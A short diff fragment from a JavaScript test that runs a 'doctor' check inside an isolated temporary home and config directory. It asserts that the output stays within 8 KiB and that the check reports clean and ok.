+    HOME: tmpHome,
+    USERPROFILE: tmpHome,
+    XDG_CONFIG_HOME: path.join(tmpHome, '.config'),
+    CREW_CONFIG_DIR: path.join(tmpHome, '.config', 'crew'),
+  };
+  const liveDoctor = runDoctor({ cwd: ROOT, env: isolatedEnv });
   assert.ok(
     Buffer.byteLength(JSON.stringify(liveDoctor), 'utf8') <= MAX_DEFAULT_JSON_BYTES,
     'live runDoctor({ cwd: ROOT }) exceeded 8 KiB',
   );
   assert.equal(liveDoctor.antigravity1xClean, true);
+  assert.equal(liveDoctor.ok, true);
 });
